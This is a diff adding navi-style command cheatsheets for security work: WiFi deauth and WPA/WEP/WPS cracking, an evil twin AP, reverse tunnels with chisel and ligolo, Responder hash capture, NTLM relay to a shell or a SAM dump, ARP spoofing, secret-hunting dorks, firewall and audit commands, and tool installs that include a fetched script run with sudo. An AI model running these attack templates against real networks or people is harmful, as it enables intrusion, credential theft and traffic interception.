+# Resolve with specific DNS server
+dig @<dns_server> <domain>
+
+# Find all IPs for a domain
+host -t A <domain>
+
+# Mass resolve subdomains
+cat <output_name>.txt | while read sub; do dig +short "$sub" | head -1; done
+
+$ domain: echo "" --- --header "Domain (e.g. example.com)"
+$ dns_type: echo -e "A\nAAAA\nMX\nNS\nTXT\nCNAME\nSOA\nSRV\nPTR\nANY" --- --header "DNS Record Type"
+$ dns_server: echo -e "8.8.8.8\n1.1.1.1\n9.9.9.9" --- --header "DNS Server"
+
+% wifi, wireless, aircrack, monitor, wpa
+
+# Show wireless interfaces
+iwconfig 2>/dev/null; iw dev
+
+# Enable monitor mode
+sudo airmon-ng start <wifi_interface>
+
+# Disable monitor mode
+sudo airmon-ng stop <wifi_mon_interface>
+
+# Kill interfering processes
+sudo airmon-ng check kill
+
+# Scan for wireless networks
+sudo airodump-ng <wifi_mon_interface>
+
+# Scan specific channel
+sudo airodump-ng -c <channel> <wifi_mon_interface>
+
+# Capture handshake for specific AP
+sudo airodump-ng -c <channel> --bssid <bssid> -w <output_name> <wifi_mon_interface>
+
+# Deauth attack (capture handshake)
+sudo aireplay-ng -0 <deauth_count> -a <bssid> <wifi_mon_interface>
+
+# Deauth specific client
+sudo aireplay-ng -0 <deauth_count> -a <bssid> -c <client_mac> <wifi_mon_interface>
+
+# Crack WPA handshake with wordlist
+aircrack-ng -w <password_list> <cap_file>
+
+# Crack WPA with hashcat (convert first)
+aircrack-ng -J <output_name> <cap_file> && hashcat -m 22000 <output_name>.hccapx <password_list>
+
+# Convert cap to hccapx (for hashcat)
+hcxpcapngtool -o <output_name>.hc22000 <cap_file>
+
+# Crack WPA with hashcat (pmkid/eapol)
+hashcat -m 22000 <output_name>.hc22000 <password_list>
+
+# Fake authentication
+sudo aireplay-ng -1 0 -a <bssid> -h <client_mac> <wifi_mon_interface>
+
+# ARP replay attack (WEP)
+sudo aireplay-ng -3 -b <bssid> -h <client_mac> <wifi_mon_interface>
+
+# Crack WEP (after collecting IVs)
+aircrack-ng <cap_file>
+
+# Show saved WiFi passwords (NetworkManager)
+sudo grep -rH psk= /etc/NetworkManager/system-connections/ 2>/dev/null
+
+# Scan with wash for WPS-enabled APs
+sudo wash -i <wifi_mon_interface>
+
+# WPS brute force with reaver
+sudo reaver -i <wifi_mon_interface> -b <bssid> -vv
+
+# WPS pixie dust attack
+sudo reaver -i <wifi_mon_interface> -b <bssid> -K 1
+
+# Create evil twin AP
+sudo airbase-ng -e "<essid>" -c <channel> <wifi_mon_interface>
+
+# Packet injection test
+sudo aireplay-ng -9 <wifi_mon_interface>
+
+$ wifi_interface: iw dev 2>/dev/null | awk '$1=="Interface"{print $2}' --- --header "WiFi Interface"
+$ wifi_mon_interface: iw dev 2>/dev/null | awk '$1=="Interface"{print $2}' --- --header "Monitor Interface"
+$ bssid: echo "" --- --header "AP BSSID (MAC address)"
+$ client_mac: echo "" --- --header "Client MAC"
+$ channel: echo -e "1\n2\n3\n4\n5\n6\n7\n8\n9\n10\n11\n36\n40\n44\n48" --- --header "Channel"
+$ deauth_count: echo -e "5\n10\n20\n50\n0" --- --header "Deauth Count (0=continuous)"
+$ cap_file: find . -name "*.cap" -o -name "*.pcap" 2>/dev/null | head -10 --- --header "Capture File"
+$ essid: echo "" --- --header "Network Name (ESSID)"
+
+% tunnel, pivot, proxy, portforward, ssh
+
+# SSH local port forward
+ssh -L <local_port>:<forward_host>:<forward_port> <user>@<target>
+
+# SSH remote port forward
+ssh -R <remote_port>:<forward_host>:<forward_port> <user>@<target>
+
+# SSH dynamic port forward (SOCKS proxy)
+ssh -D <local_port> <user>@<target>
+
+# SSH port forward in background
+ssh -fN -L <local_port>:<forward_host>:<forward_port> <user>@<target>
+
+# SSH SOCKS proxy in background
+ssh -fN -D <local_port> <user>@<target>
+
+# Chisel: start server
+chisel server -p <lport> --reverse
+
+# Chisel: client reverse SOCKS
+chisel client <lhost>:<lport> R:socks
+
+# Chisel: client reverse port forward
+chisel client <lhost>:<lport> R:<local_port>:<forward_host>:<forward_port>
+
+# Chisel: client forward port
+chisel client <lhost>:<lport> <local_port>:<forward_host>:<forward_port>
+
+# Ligolo-ng: start proxy server
+ligolo-proxy -selfcert
+
+# Ligolo-ng: start agent (on target)
+ligolo-agent -connect <lhost>:11601 -ignore-cert
+
+# Socat: port forward
+socat TCP-LISTEN:<local_port>,fork TCP:<forward_host>:<forward_port>
+
+# Socat: port forward (background)
+socat TCP-LISTEN:<local_port>,fork TCP:<forward_host>:<forward_port> &
+
+# Use proxychains with SOCKS proxy
+proxychains4 <command>
+
+# Edit proxychains config
+$EDITOR /etc/proxychains4.conf
+
+# Use proxychains with nmap
+proxychains4 nmap -sT -Pn <target>
+
+# sshuttle: VPN over SSH
+sudo sshuttle -r <user>@<target> <subnet>
+
+# sshuttle: VPN with SSH key
+sudo sshuttle -r <user>@<target> --ssh-cmd "ssh -i <ssh_key>" <subnet>
+
+# Plink (Windows SSH): port forward
+plink.exe -L <local_port>:<forward_host>:<forward_port> <user>@<target>
+
+# Netsh (Windows): port forward
+netsh interface portproxy add v4tov4 listenport=<local_port> listenaddress=0.0.0.0 connectport=<forward_port> connectaddress=<forward_host>
+
+# Netsh: show port forwards
+netsh interface portproxy show all
+
+# Netsh: remove port forward
+netsh interface portproxy delete v4tov4 listenport=<local_port> listenaddress=0.0.0.0
+
+$ local_port: echo -e "8080\n9050\n1080\n4444\n8888" --- --header "Local Port"
+$ remote_port: echo -e "8080\n9050\n1080" --- --header "Remote Port"
+$ forward_host: echo -e "127.0.0.1\n<target>" --- --header "Forward Host"
+$ forward_port: echo -e "80\n443\n3306\n5432\n8080\n3389\n5985" --- --header "Forward Port"
+$ ssh_key: find ~/.ssh -name "id_*" ! -name "*.pub" 2>/dev/null --- --header "SSH Key"
+
+% burp, proxy, intercept, web, testing
+
+# Start Burp Suite
+burpsuite &
+
+# Start Burp Suite Community
+burpsuite --disable-auto-update &
+
+# Configure browser proxy for Burp (manual)
+# Set HTTP/HTTPS proxy to 127.0.0.1:8080
+
+# curl through Burp proxy
+curl -x http://127.0.0.1:8080 -k <url>
+
+# wget through Burp proxy
+wget --proxy=on -e http_proxy=http://127.0.0.1:8080 -e https_proxy=http://127.0.0.1:8080 --no-check-certificate <url>
+
+# Set Burp proxy for all shell commands
+export http_proxy=http://127.0.0.1:8080 && export https_proxy=http://127.0.0.1:8080
+
+# Unset proxy
+unset http_proxy https_proxy
+
+# mitmproxy: start interactive proxy
+mitmproxy -p 8080
+
+# mitmproxy: dump mode (non-interactive)
+mitmdump -p 8080
+
+# mitmproxy: web interface
+mitmweb -p 8080
+
+# mitmproxy: save traffic
+mitmdump -p 8080 -w <output_name>.flow
+
+# mitmproxy: replay saved traffic
+mitmdump -p 8080 -S <output_name>.flow
+
+# mitmproxy: modify headers
+mitmdump -p 8080 --setheader "/~q/User-Agent/CustomAgent"
+
+# mitmproxy: filter specific host
+mitmdump -p 8080 --set "view_filter=~d <domain>"
+
+# ZAP: start OWASP ZAP
+zaproxy &
+
+# ZAP: quick scan from CLI
+zap-cli quick-scan <url>
+
+# ZAP: active scan from CLI
+zap-cli active-scan <url>
+
+# ZAP: spider from CLI
+zap-cli spider <url>
+
+% recon, osint, information, gathering
+
+# theHarvester: search emails and subdomains
+theHarvester -d <domain> -b <theharvester_source>
+
+# theHarvester: all sources
+theHarvester -d <domain> -b all
+
+# theHarvester: limit results
+theHarvester -d <domain> -b <theharvester_source> -l <result_limit>
+
+# Shodan: search from CLI
+shodan search '<shodan_query>'
+
+# Shodan: host info
+shodan host <target>
+
+# Shodan: count results
+shodan count '<shodan_query>'
+
+# Shodan: show my IP
+shodan myip
+
+# Shodan: download results
+shodan download results '<shodan_query>'
+
+# Shodan: parse downloaded results
+shodan parse results.json.gz
+
+# Google dork: find login pages
+# site:<domain> inurl:login OR inurl:admin
+
+# Google dork: find exposed files
+# site:<domain> filetype:pdf OR filetype:doc OR filetype:xls
+
+# Google dork: find directory listings
+# site:<domain> intitle:"index of"
+
+# Google dork: find configuration files
+# site:<domain> filetype:env OR filetype:config OR filetype:ini
+
+# WaybackURLs: find old URLs
+waybackurls <domain>
+
+# WaybackURLs: filter interesting paths
+waybackurls <domain> | grep -E '\.(php|asp|aspx|jsp|json|xml|config|env|sql|bak|old|log)'
+
+# Check if email is in breaches (HIBP)
+# Visit https://haveibeenpwned.com/
+
+# GitHub dork: search for secrets
+# Use https://github.com/search with queries like:
+# "<domain>" password OR secret OR token OR api_key
+
+# Censys: search from CLI
+censys search '<shodan_query>'
+
+# Nuclei: vulnerability scanner
+nuclei -u <url>
+
+# Nuclei: scan with specific template
+nuclei -u <url> -t <nuclei_template>
+
+# Nuclei: scan with severity filter
+nuclei -u <url> -severity <severity>
+
+# Nuclei: scan list of targets
+nuclei -l <target_list> -severity <severity>
+
+# Nuclei: update templates
+nuclei -ut
+
+# Whatweb: web technology fingerprint
+whatweb <url>
+
+# Wappalyzer (CLI): tech detection
+wappalyzer <url> 2>/dev/null
+
+# Wafw00f: detect WAF
+wafw00f <url>
+
+$ theharvester_source: echo -e "google\nbing\nbaidu\nlinkedin\ntwitter\nvirustotal\nthreatcrowd\ncrtsh\nnetcraft\nyahoo\nall" --- --header "Source"
+$ result_limit: echo -e "100\n500\n1000" --- --header "Result Limit"
+$ shodan_query: echo "" --- --header "Shodan Query (e.g. apache country:US)"
+$ nuclei_template: echo -e "cves/\ntechnologies/\nhttp/\nnetwork/\nssl/\nmisconfiguration/\nexposures/" --- --header "Nuclei Template"
+$ severity: echo -e "info\nlow\nmedium\nhigh\ncritical" --- --header "Severity"
+$ target_list: find . -name "*.txt" 2>/dev/null | head -10 --- --header "Target List File"
+
+% responder, ntlm, mitm, poison, relay
+
+# Start Responder (capture hashes)
+sudo responder -I <interface>
+
+# Start Responder (analyze mode only)
+sudo responder -I <interface> -A
+
+# Start Responder with WPAD
+sudo responder -I <interface> -wrf
+
+# Show captured hashes
+cat /usr/share/responder/logs/*.txt 2>/dev/null; cat /opt/Responder/logs/*.txt 2>/dev/null
+
+# NTLM relay with impacket
+impacket-ntlmrelayx -t <target> -smb2support
+
+# NTLM relay to get shell
+impacket-ntlmrelayx -t <target> -smb2support -e shell.exe
+
+# NTLM relay to dump SAM
+impacket-ntlmrelayx -t <target> -smb2support --dump-sam
+
+# NTLM relay with target list
+impacket-ntlmrelayx -tf targets.txt -smb2support
+
+# ARP spoofing with arpspoof
+sudo arpspoof -i <interface> -t <target> <gateway>
+
+# ARP spoofing (both ways)
+sudo arpspoof -i <interface> -t <target> <gateway> & sudo arpspoof -i <interface> -t <gateway> <target>
+
+# Enable IP forwarding
+sudo sysctl -w net.ipv4.ip_forward=1
+
+# Disable IP forwarding
+sudo sysctl -w net.ipv4.ip_forward=0
+
+# Bettercap: start
+sudo bettercap -iface <interface>
+
+# Bettercap: ARP spoof + sniff
+sudo bettercap -iface <interface> -eval "set arp.spoof.targets <target>; arp.spoof on; net.sniff on"
+
+# Ettercap: ARP poisoning
+sudo ettercap -T -M arp:remote /<target>// /<gateway>//
+
+$ gateway: ip route | awk '/default/{print $3}' --- --header "Gateway IP"
+
+% firewall, iptables, nftables, security, network
+
+# Show iptables rules
+sudo iptables -L -n -v
+
+# Show iptables rules (numbered)
+sudo iptables -L -n --line-numbers
+
+# Show NAT table
+sudo iptables -t nat -L -n -v
+
+# Flush all iptables rules
+sudo iptables -F
+
+# Block incoming IP
+sudo iptables -A INPUT -s <target> -j DROP
+
+# Block outgoing to IP
+sudo iptables -A OUTPUT -d <target> -j DROP
+
+# Allow incoming port
+sudo iptables -A INPUT -p tcp --dport <port> -j ACCEPT
+
+# Block incoming port
+sudo iptables -A INPUT -p tcp --dport <port> -j DROP
+
+# Allow established connections
+sudo iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT
+
+# Log dropped packets
+sudo iptables -A INPUT -j LOG --log-prefix "DROPPED: " --log-level 4
+
+# Save iptables rules
+sudo iptables-save > /etc/iptables/iptables.rules
+
+# Restore iptables rules
+sudo iptables-restore < /etc/iptables/iptables.rules
+
+# Port redirect (port forward)
+sudo iptables -t nat -A PREROUTING -p tcp --dport <port> -j REDIRECT --to-port <forward_port>
+
+# Show nftables rules
+sudo nft list ruleset
+
+# Show nftables tables
+sudo nft list tables
+
+# Flush nftables
+sudo nft flush ruleset
+
+# Add nftables rule: block IP
+sudo nft add rule inet filter input ip saddr <target> drop
+
+# Add nftables rule: allow port
+sudo nft add rule inet filter input tcp dport <port> accept
+
+# UFW: show status
+sudo ufw status verbose
+
+# UFW: enable firewall
+sudo ufw enable
+
+# UFW: allow port
+sudo ufw allow <port>
+
+# UFW: deny port
+sudo ufw deny <port>
+
+# UFW: allow from IP
+sudo ufw allow from <target>
+
+# UFW: delete rule
+sudo ufw delete allow <port>
+
+# UFW: reset all rules
+sudo ufw reset
+
+# Fail2ban: show status
+sudo fail2ban-client status
+
+# Fail2ban: show jail status
+sudo fail2ban-client status <jail>
+
+# Fail2ban: unban IP
+sudo fail2ban-client set <jail> unbanip <target>
+
+# Fail2ban: ban IP manually
+sudo fail2ban-client set <jail> banip <target>
+
+$ jail: sudo fail2ban-client status 2>/dev/null | grep "Jail list" | sed 's/.*://;s/,/\n/g;s/ //g' --- --header "Fail2ban Jail"
+
+% lynis, audit, hardening, security, defense
+
+# Run full system audit
+sudo lynis audit system
+
+# Run quick audit
+sudo lynis audit system --quick
+
+# Run audit with specific profile
+sudo lynis audit system --profile <profile>
+
+# Show lynis report
+cat /var/log/lynis-report.dat
+
+# Show lynis warnings
+grep Warning /var/log/lynis-report.dat
+
+# Show lynis suggestions
+grep Suggestion /var/log/lynis-report.dat
+
+# Check for rootkits (rkhunter)
+sudo rkhunter --check
+
+# Update rkhunter database
+sudo rkhunter --update
+
+# Check for rootkits (chkrootkit)
+sudo chkrootkit
+
+# Audit SSH config
+sudo sshd -T | grep -E 'permit|password|root|key|auth'
+
+# Check for open ports
+ss -tulnp
+
+# Check for suspicious processes
+ps aux | grep -v '\[' | sort -rnk 3 | head -20
+
+# Check for files with no owner
+find / -nouser -o -nogroup 2>/dev/null | head -20
+
+# Check for world-writable files in /etc
+find /etc -perm -002 -type f 2>/dev/null
+
+# Check for weak file permissions
+find / -perm -777 -type f 2>/dev/null | grep -v proc | head -20
+
+# List all listening services
+sudo lsof -i -P -n | grep LISTEN
+
+# Show active network connections
+ss -tunapl
+
+# Check login attempts
+journalctl -u sshd --since "1 hour ago" | grep -i "failed\|invalid"
+
+# Show failed login attempts
+lastb | head -20
+
+# Show successful logins
+last | head -20
+
+# Check for suspicious cron jobs
+for user in $(cut -f1 -d: /etc/passwd); do crontab -u $user -l 2>/dev/null | grep -v '^#' | grep -v '^$' && echo "---$user---"; done
+
+# Scan for malware (ClamAV)
+sudo clamscan -r --infected <scan_path>
+
+# Update ClamAV signatures
+sudo freshclam
+
+# Check system integrity (AIDE)
+sudo aide --check
+
+# Initialize AIDE database
+sudo aide --init
+
+$ profile: echo -e "default\nserver\nworkstation" --- --header "Audit Profile"
+$ scan_path: echo -e "/home\n/tmp\n/var/tmp\n/dev/shm\n/" --- --header "Scan Path"
+
+% hash, identify, crack, lookup
+
+# Identify hash type (hashid)
+hashid '<hash_value>'
+
+# Identify hash type with hashcat mode
+hashid -m '<hash_value>'
+
+# Identify hash type (hash-identifier)
+hash-identifier
+
+# Identify hash with nth (Name That Hash)
+nth -t '<hash_value>'
+
+# Identify with nth (file of hashes)
+nth -f <hash_file>
+
+# Online hash lookup (API)
+curl -s "https://hashtoolkit.com/reverse-hash?hash=<hash_value>" 2>/dev/null | grep -oP 'class="res-text">\K[^<]+'
+
+# Generate hash list for comparison
+echo -n '<plaintext>' | md5sum | awk '{print $1}'
+echo -n '<plaintext>' | sha1sum | awk '{print $1}'
+echo -n '<plaintext>' | sha256sum | awk '{print $1}'
+
+# Check hash against common formats
+python3 -c "
+h='<hash_value>'
+l=len(h)
+types={32:'MD5/NTLM',40:'SHA1',56:'SHA224',64:'SHA256',96:'SHA384',128:'SHA512'}
+print(f'Length: {l}, Possible: {types.get(l,\"Unknown\")}')"
+
+$ hash_value: echo "" --- --header "Hash to identify/lookup"
+
+% install, security, tools, arch, pacman, paru
+
+# Install nmap
+paru -S nmap
+
+# Install Metasploit
+paru -S metasploit
+
+# Install Burp Suite Community
+paru -S burpsuite
+
+# Install sqlmap
+paru -S sqlmap
+
+# Install John the Ripper
+paru -S john
+
+# Install hashcat
+paru -S hashcat
+
+# Install hydra
+paru -S hydra
+
+# Install gobuster
+paru -S gobuster
+
+# Install ffuf
+paru -S ffuf
+
+# Install nikto
+paru -S nikto
+
+# Install Wireshark
+paru -S wireshark-qt
+
+# Install aircrack-ng
+paru -S aircrack-ng
+
+# Install radare2
+paru -S radare2
+
+# Install Ghidra
+paru -S ghidra
+
+# Install binwalk
+paru -S binwalk
+
+# Install steghide
+paru -S steghide
+
+# Install pwntools
+pip install pwntools
+
+# Install enum4linux-ng
+paru -S enum4linux-ng
+
+# Install Responder
+paru -S responder
+
+# Install Impacket
+paru -S impacket
+
+# Install CrackMapExec
+paru -S crackmapexec
+
+# Install SecLists wordlists
+paru -S seclists
+
+# Install wordlists (rockyou etc)
+paru -S wordlists
+
+# Install rustscan
+paru -S rustscan
+
+# Install masscan
+paru -S masscan
+
+# Install chisel
+paru -S chisel-bin
+
+# Install nuclei
+paru -S nuclei
+
+# Install subfinder
+paru -S subfinder
+
+# Install httpx
+paru -S httpx
+
+# Install theHarvester
+paru -S theharvester
+
+# Install Bettercap
+paru -S bettercap
+
+# Install mitmproxy
+paru -S mitmproxy
+
+# Install Lynis
+paru -S lynis
+
+# Install rkhunter
+paru -S rkhunter
+
+# Install ClamAV
+paru -S clamav
+
+# Install GDB + GEF
+paru -S gdb gef
+
+# Install checksec
+paru -S checksec
+
+# Install ROPgadget
+pip install ROPGadget
+
+# Install ropper
+pip install ropper
+
+# Install one_gadget
+gem install one_gadget
+
+# Install pspy (process spy)
+paru -S pspy-bin
+
+# Install Shodan CLI
+pip install shodan
+
+# Install wafw00f
+pip install wafw00f
+
+# Install ZAP
+paru -S zaproxy
+
+# Install all common security tools (batch)
+paru -S --needed nmap masscan sqlmap john hashcat hydra gobuster ffuf nikto wireshark-qt aircrack-ng binwalk steghide seclists wordlists nuclei subfinder httpx lynis rkhunter
+
+# Install BlackArch repo (access to 2800+ tools)
+curl -O https://blackarch.org/strap.sh && chmod +x strap.sh && sudo ./strap.sh
